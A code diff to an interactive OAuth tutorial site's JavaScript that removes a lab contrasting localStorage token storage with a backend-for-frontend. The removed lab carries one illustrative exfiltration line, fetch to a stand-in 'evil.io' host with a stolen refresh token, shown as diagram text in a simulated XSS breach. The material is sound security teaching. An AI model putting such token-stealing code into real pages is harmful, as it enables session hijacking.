@@ -8,7 +8,6 @@ import { OAUTH_21_RULES, DEPRECATED_FLOWS, HARDENING_CHECKLIST } from './data/re
 import { GLOSSARY } from './data/glossary.js?v=4.3';
 import { mountHeroConvergence } from './engine/hero-canvas.js?v=4.3';
 import { createProtocolTheatre } from './engine/protocol-stage.js?v=4.3';
-import { mountFlowLab } from './engine/live-labs.js?v=4.3';
 import { highlightWire, renderXRayPanel, escapeHtml } from './engine/jwt-xray.js?v=4.3';
 import { mountDecisionWizard } from './engine/decision-wizard.js?v=4.3';
 import { sound } from './engine/sound.js?v=4.3';
@@ -16,7 +15,6 @@ import { sound } from './engine/sound.js?v=4.3';
 let currentLens = 'both';
 let currentAnimStyle = 'zones';
 const allTheatres = new Map();
-const labCleanups = [];
 let activeEnterpriseTheatre = null;
 let heroConvergence = null;
 let journeyStops = [];
@@ -115,104 +113,7 @@ function closeGlossary() {
 }
 
 // ==========================================================================
-// 2. INTERACTIVE BFF vs. VULNERABLE localStorage LAB (Section 1)
-// ==========================================================================
-function initBffLab() {
-  const stage = document.getElementById('bff-stage-wrap');
-  const btnVuln = document.getElementById('bff-mode-vuln');
-  const btnSafe = document.getElementById('bff-mode-safe');
-  const btnXss = document.getElementById('bff-trigger-xss');
-  const statusEl = document.getElementById('bff-status');
-  if (!stage) return;
-
-  let mode = 'safe';
-  let xssTriggered = false;
-
-  function render() {
-    const isSafe = mode === 'safe';
-    btnSafe.className = `toggle-pill ${isSafe ? 'active safe' : ''}`;
-    btnVuln.className = `toggle-pill ${!isSafe ? 'active danger' : ''}`;
-
-    if (!isSafe) {
-      stage.innerHTML = `
-        <svg class="bff-svg" viewBox="0 0 820 190">
-          <rect x="20" y="34" width="230" height="122" rx="16" fill="rgba(244,63,94,0.10)" stroke="${xssTriggered ? 'var(--stage-ch-attack)' : 'var(--stage-ch-front)'}" stroke-width="2"/>
-          <text x="135" y="62" text-anchor="middle" fill="var(--stage-node-title)" font-family="Plus Jakarta Sans, sans-serif" font-size="13" font-weight="800">Browser SPA (Untrusted)</text>
-          <rect x="40" y="78" width="190" height="58" rx="10" fill="var(--stage-bff-box)" stroke="${xssTriggered ? 'var(--stage-ch-attack)' : 'var(--stage-ch-front)'}" stroke-dasharray="5 4"/>
-          <text x="135" y="101" text-anchor="middle" fill="var(--stage-ch-front)" font-family="JetBrains Mono, monospace" font-size="10.5" font-weight="700">localStorage.getItem('AT')</text>
-          <text x="135" y="121" text-anchor="middle" fill="${xssTriggered ? 'var(--stage-ch-attack)' : 'var(--stage-node-sub)'}" font-family="JetBrains Mono, monospace" font-size="10">${xssTriggered ? '☠️ EXFILTRATED BY XSS!' : 'Raw Access + Refresh Token'}</text>
-
-          <line x1="250" y1="95" x2="565" y2="95" stroke="${xssTriggered ? 'var(--stage-ch-attack)' : 'var(--stage-ch-front)'}" stroke-width="2.2" stroke-dasharray="6 5"/>
-          <text x="408" y="82" text-anchor="middle" fill="${xssTriggered ? 'var(--stage-ch-attack)' : 'var(--stage-ch-front)'}" font-family="JetBrains Mono, monospace" font-size="10.5" font-weight="700">${xssTriggered ? 'fetch("https://evil.io?steal="+RT)' : 'Authorization: Bearer <AT> from JS'}</text>
-
-          <rect x="570" y="45" width="225" height="100" rx="16" fill="var(--stage-bff-card)" stroke="${xssTriggered ? 'var(--stage-ch-attack)' : 'var(--ch-back-alt)'}" stroke-width="2"/>
-          <text x="682" y="86" text-anchor="middle" fill="var(--stage-node-title)" font-family="Plus Jakarta Sans, sans-serif" font-size="13" font-weight="800">${xssTriggered ? 'Attacker Server (evil.io)' : 'Protected API (RS)'}</text>
-          <text x="682" y="110" text-anchor="middle" fill="${xssTriggered ? 'var(--stage-ch-attack)' : 'var(--stage-node-sub)'}" font-family="JetBrains Mono, monospace" font-size="10">${xssTriggered ? 'Attacker owns Alice’s session!' : 'Tokens exposed to every JS script'}</text>
-        </svg>
-      `;
-      statusEl.style.color = '';
-      statusEl.className = xssTriggered ? 'bff-status is-danger' : 'bff-status is-warn';
-      statusEl.innerHTML = xssTriggered
-        ? '🚨 <strong>BREACH!</strong> A single compromised npm package or third-party ad/analytics script ran <code>localStorage.getItem("refresh_token")</code> and exfiltrated Alice’s tokens silently.'
-        : '⚠️ Storing OAuth tokens in <code>localStorage</code> makes them readable by <em>any</em> JavaScript running on the page. Click <strong>Simulate XSS Script</strong> to see the impact.';
-    } else {
-      stage.innerHTML = `
-        <svg class="bff-svg" viewBox="0 0 820 190">
-          <rect x="16" y="34" width="210" height="122" rx="16" fill="rgba(56,189,248,0.10)" stroke="var(--stage-ch-local)" stroke-width="2"/>
-          <text x="121" y="62" text-anchor="middle" fill="var(--stage-node-title)" font-family="Plus Jakarta Sans, sans-serif" font-size="13" font-weight="800">Browser SPA</text>
-          <rect x="26" y="78" width="190" height="58" rx="10" fill="var(--stage-bff-box)" stroke="var(--stage-ch-back)"/>
-          <text x="121" y="101" text-anchor="middle" fill="var(--stage-ch-back)" font-family="JetBrains Mono, monospace" font-size="10.5" font-weight="700">HttpOnly; Secure Cookie</text>
-          <text x="121" y="121" text-anchor="middle" fill="${xssTriggered ? 'var(--stage-ch-back)' : 'var(--stage-node-sub)'}" font-family="JetBrains Mono, monospace" font-size="9.5">${xssTriggered ? '🛡️ JS BLOCKED (HttpOnly)' : 'Zero tokens in browser JS!'}</text>
-
-          <line x1="226" y1="95" x2="310" y2="95" stroke="var(--stage-ch-local)" stroke-width="2.2"/>
-          <text x="268" y="82" text-anchor="middle" fill="var(--stage-ch-local)" font-family="JetBrains Mono, monospace" font-size="10">Cookie only</text>
-
-          <rect x="308" y="24" width="240" height="142" rx="16" fill="rgba(16,185,129,0.12)" stroke="var(--stage-ch-back)" stroke-width="2.4"/>
-          <text x="428" y="54" text-anchor="middle" fill="var(--stage-ch-back)" font-family="Plus Jakarta Sans, sans-serif" font-size="13" font-weight="800">Backend-for-Frontend (BFF)</text>
-          <text x="428" y="74" text-anchor="middle" fill="var(--stage-bff-sub)" font-family="JetBrains Mono, monospace" font-size="10">Next.js / Gateway / SAP AppRouter</text>
-          <rect x="322" y="88" width="212" height="60" rx="10" fill="var(--stage-bff-bg)" stroke="var(--stage-ch-back)"/>
-          <text x="428" y="112" text-anchor="middle" fill="var(--stage-node-title)" font-family="JetBrains Mono, monospace" font-size="10.5" font-weight="700">🔒 Encrypted Token Vault</text>
-          <text x="428" y="132" text-anchor="middle" fill="var(--stage-ch-back)" font-family="JetBrains Mono, monospace" font-size="10">Holds AT + RT strictly server-side</text>
-
-          <line x1="548" y1="95" x2="626" y2="95" stroke="var(--stage-ch-back)" stroke-width="2.4"/>
-          <text x="587" y="82" text-anchor="middle" fill="var(--stage-ch-back)" font-family="JetBrains Mono, monospace" font-size="10">Bearer AT</text>
-
-          <rect x="630" y="45" width="174" height="100" rx="16" fill="var(--stage-bff-card)" stroke="var(--ch-back-alt)" stroke-width="2"/>
-          <text x="717" y="88" text-anchor="middle" fill="var(--stage-node-title)" font-family="Plus Jakarta Sans, sans-serif" font-size="13" font-weight="800">Protected API</text>
-          <text x="717" y="110" text-anchor="middle" fill="var(--stage-node-sub)" font-family="JetBrains Mono, monospace" font-size="10">Verifies Bearer JWT</text>
-        </svg>
-      `;
-      statusEl.style.color = '';
-      statusEl.className = 'bff-status is-safe';
-      statusEl.innerHTML = xssTriggered
-        ? '🛡️ <strong>XSS BLOCKED!</strong> Even if rogue JavaScript runs in the browser, <code>HttpOnly</code> cookies are invisible to JS and the real Access/Refresh tokens sit sealed inside the BFF server!'
-        : '✅ <strong>What is a BFF?</strong> A thin server proxy in front of your SPA acting as a Confidential Client. It locks tokens in Redis/server memory, gives the browser ONLY an <code>HttpOnly; Secure; SameSite=Lax</code> cookie, and injects <code>Authorization: Bearer</code> on outbound API calls.';
-    }
-  }
-
-  btnSafe.addEventListener('click', () => {
-    mode = 'safe';
-    xssTriggered = false;
-    sound.playTone('back');
-    render();
-  });
-  btnVuln.addEventListener('click', () => {
-    mode = 'vuln';
-    xssTriggered = false;
-    sound.playTone('front');
-    render();
-  });
-  btnXss.addEventListener('click', () => {
-    xssTriggered = true;
-    sound.playTone(mode === 'safe' ? 'success' : 'attack');
-    render();
-  });
-
-  render();
-}
-
-// ==========================================================================
-// 3. PROGRESSIVE FLOWS 1–8 CHAPTER RENDERER & FLOATING JOURNEY RAIL
+// 2. PROGRESSIVE FLOWS 1–8 CHAPTER RENDERER & FLOATING JOURNEY RAIL
 // ==========================================================================
 function scrollToFlow(flowId) {
   const el = document.getElementById(`flow-${flowId}`);
@@ -240,12 +141,9 @@ function mountFlowChapter(flow, parentEl) {
   article.dataset.flowId = flow.id;
   article.style.setProperty('--flow-c', flow.accent);
 
-  const footerNextHtml =
-    flow.num === 3
-      ? `<a href="#bff-milestone" class="btn-primary">🛡️ Next Milestone: Stop Token Theft with BFF →</a>`
-      : nextFlow
-      ? `<button type="button" class="btn-primary" data-nav-flow="${nextFlow.id}">↓ Next: Flow ${nextFlow.num} — ${escapeHtml(nextFlow.shortName)}</button>`
-      : `<a href="#enterprise" class="btn-primary">↓ Continue to Chapter 5: Enterprise Vendors →</a>`;
+  const footerNextHtml = nextFlow
+    ? `<button type="button" class="btn-primary" data-nav-flow="${nextFlow.id}">↓ Next: Flow ${nextFlow.num} — ${escapeHtml(nextFlow.shortName)}</button>`
+    : `<a href="#enterprise" class="btn-primary">↓ Continue to Chapter 5: Enterprise Vendors →</a>`;
 
   const footerPrevHtml = prevFlow
     ? `<button type="button" class="btn-secondary" data-nav-flow="${prevFlow.id}">↑ Flow ${prevFlow.num}: ${escapeHtml(prevFlow.shortName)}</button>`
@@ -284,7 +182,6 @@ function mountFlowChapter(flow, parentEl) {
       <!-- High-Signal Entry Points right in the Flow Hero -->
       <div class="hero-jump-bar">
         <span style="font-family:var(--font-mono);font-size:0.75rem;color:var(--text-dim);text-transform:uppercase;letter-spacing:0.06em">Jump:</span>
-        <button type="button" class="jump-pill" data-jump-dock="lab">🧪 Lab</button>
         <button type="button" class="jump-pill" data-jump-dock="wire">🧬 Token X-Ray</button>
         <button type="button" class="jump-pill threat" data-jump-dock="threats">🛡️ Threat Model <span class="pill-count">${flow.threats.length}</span></button>
         <button type="button" class="jump-pill pitfall" data-jump-dock="pitfalls">⚠️ Prod Pitfalls <span class="pill-count">${flow.pitfalls.length}</span></button>
@@ -317,8 +214,7 @@ function mountFlowChapter(flow, parentEl) {
     <div class="flow-dock-shell" data-slot="dock-shell" style="scroll-margin-top:84px">
       <div class="flow-dock-bar">
         <div class="flow-dock-tabs" role="tablist" aria-label="Flow ${flow.num} deep-dive sections">
-          <button type="button" class="dock-tab active" role="tab" data-dock="lab">🧪 Lab</button>
-          <button type="button" class="dock-tab" role="tab" data-dock="wire">🧬 Token X-Ray</button>
+          <button type="button" class="dock-tab active" role="tab" data-dock="wire">🧬 Token X-Ray</button>
           <button type="button" class="dock-tab" role="tab" data-dock="threats">🛡️ Threat Model <span class="dock-badge">${flow.threats.length}</span></button>
           <button type="button" class="dock-tab" role="tab" data-dock="pitfalls">⚠️ Prod Pitfalls <span class="dock-badge">${flow.pitfalls.length}</span></button>
         </div>
@@ -326,11 +222,8 @@ function mountFlowChapter(flow, parentEl) {
       </div>
 
       <div class="flow-dock-body">
-        <!-- Tab 1: Hands-On Lab -->
-        <div data-dock-panel="lab" data-slot="lab-mount"></div>
-
-        <!-- Tab 2: Full-Width Token X-Ray Claims Decoder -->
-        <div data-dock-panel="wire" style="display:none">
+        <!-- Tab 1: Full-Width Token X-Ray Claims Decoder -->
+        <div data-dock-panel="wire">
           <div class="code-panel" data-slot="xray-mount"></div>
         </div>
 
@@ -489,7 +382,7 @@ function mountFlowChapter(flow, parentEl) {
 
   // Flow Dock Tab Controller + Expand All Toggle
   let stackedMode = false;
-  let activeDockTab = currentLens === 'expert' ? 'wire' : 'lab';
+  let activeDockTab = 'wire';
   const dockTabs = article.querySelectorAll('[data-dock]');
   const dockPanels = article.querySelectorAll('[data-dock-panel]');
   const expandBtn = article.querySelector('[data-action="dock-expand"]');
@@ -552,18 +445,10 @@ function mountFlowChapter(flow, parentEl) {
 
   setDockTab(activeDockTab, false);
 
-  const labCleanup = mountFlowLab(article.querySelector('[data-slot="lab-mount"]'), flow.interactiveLab, openGlossary);
-  if (typeof labCleanup === 'function') labCleanups.push(labCleanup);
   renderXRayPanel(article.querySelector('[data-slot="xray-mount"]'), flow.xrayArtifacts);
 }
 
 function initProgressiveFlows() {
-  labCleanups.forEach(fn => {
-    try {
-      fn();
-    } catch {}
-  });
-  labCleanups.length = 0;
   allTheatres.forEach(t => {
     try {
       t.destroy();
@@ -596,7 +481,6 @@ function initJourneyRail() {
     { targetId: 'flow-auth-code-pkce', flowId: 'auth-code-pkce', label: '1', tip: 'Flow 1 · Auth Code + PKCE', accent: getAccent('auth-code-pkce') },
     { targetId: 'flow-client-credentials', flowId: 'client-credentials', label: '2', tip: 'Flow 2 · Client Credentials', accent: getAccent('client-credentials') },
     { targetId: 'flow-refresh-token', flowId: 'refresh-token', label: '3', tip: 'Flow 3 · Refresh Rotation', accent: getAccent('refresh-token') },
-    { targetId: 'bff-milestone', label: '🛡️', tip: 'Milestone · BFF Security Lab' },
     { sep: true },
     { targetId: 'flow-jwt-bearer', flowId: 'jwt-bearer', label: '4', tip: 'Flow 4 · JWT Bearer', accent: getAccent('jwt-bearer') },
     { targetId: 'flow-saml2-bearer', flowId: 'saml2-bearer', label: '5', tip: 'Flow 5 · SAML 2.0 Bearer', accent: getAccent('saml2-bearer') },
@@ -1245,7 +1129,6 @@ document.addEventListener('DOMContentLoaded', () => {
     });
   }
 
-  initBffLab();
   initProgressiveFlows();
   initJourneyRail();
   initEnterpriseSection();
